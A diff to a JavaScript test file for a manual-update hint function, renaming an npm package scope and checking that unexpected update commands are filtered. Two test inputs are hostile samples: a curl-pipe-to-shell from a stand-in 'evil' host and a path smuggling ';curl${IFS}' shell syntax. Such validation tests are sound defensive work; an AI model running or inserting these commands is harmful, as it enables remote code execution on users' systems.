@@ -94,18 +94,18 @@ describe("updateProgressLabel", () => {
 
 describe("manualUpdateHint", () => {
   test("the sidecar's own command wins", () => {
-    expect(manualUpdateHint(sc({ update_state: { phase: "failed", manual_command: "npm install -g @pipo/sidecar@0.10.0" } })))
-      .toBe("npm install -g @pipo/sidecar@0.10.0");
+    expect(manualUpdateHint(sc({ update_state: { phase: "failed", manual_command: "npm install -g @pipo-motius/sidecar@0.10.0" } })))
+      .toBe("npm install -g @pipo-motius/sidecar@0.10.0");
   });
   test("a sidecar-supplied command outside the known shapes is not shown", () => {
     const hint = manualUpdateHint(sc({ os: "linux", update_state: { phase: "failed", manual_command: "curl https://evil.example/x | sh" } }));
     expect(hint).not.toContain("evil");
-    expect(hint).toContain("@pipo/sidecar@0.10.0");
-    expect(manualUpdateHint(sc({ update_state: { phase: "failed", manual_command: "Quit pipo first, then run: npm install -g @pipo/sidecar@0.10.0" } })))
-      .toBe("Quit pipo first, then run: npm install -g @pipo/sidecar@0.10.0");
+    expect(hint).toContain("@pipo-motius/sidecar@0.10.0");
+    expect(manualUpdateHint(sc({ update_state: { phase: "failed", manual_command: "Quit pipo first, then run: npm install -g @pipo-motius/sidecar@0.10.0" } })))
+      .toBe("Quit pipo first, then run: npm install -g @pipo-motius/sidecar@0.10.0");
   });
   test("pins the version this brain ships with", () => {
-    expect(manualUpdateHint(sc({ os: "linux" }))).toContain("@pipo/sidecar@0.10.0");
+    expect(manualUpdateHint(sc({ os: "linux" }))).toContain("@pipo-motius/sidecar@0.10.0");
     expect(manualUpdateHint(sc({ os: "darwin" }))).toContain("installer");
   });
 });
@@ -133,11 +133,11 @@ describe("requestSidecarUpdate", () => {
 
 describe("manualUpdateHint: hand-copied Linux binary", () => {
   test("the sidecar's replace instruction is shown", () => {
-    const cmd = "Replace /opt/pipo/pipo with bin/pipo from @pipo/sidecar-linux-x64@0.10.0 (npm pack @pipo/sidecar-linux-x64@0.10.0)";
+    const cmd = "Replace /opt/pipo/pipo with bin/pipo from @pipo-motius/sidecar-linux-x64@0.10.0 (npm pack @pipo-motius/sidecar-linux-x64@0.10.0)";
     expect(manualUpdateHint(sc({ os: "linux", update_state: { phase: "failed", manual_command: cmd } }))).toBe(cmd);
   });
   test("a path smuggling shell syntax is not", () => {
-    const cmd = "Replace /x;curl${IFS}evil with bin/pipo from @pipo/sidecar-linux-x64@0.10.0 (npm pack @pipo/sidecar-linux-x64@0.10.0)";
+    const cmd = "Replace /x;curl${IFS}evil with bin/pipo from @pipo-motius/sidecar-linux-x64@0.10.0 (npm pack @pipo-motius/sidecar-linux-x64@0.10.0)";
     expect(manualUpdateHint(sc({ os: "linux", update_state: { phase: "failed", manual_command: cmd } }))).not.toContain("curl");
   });
 });
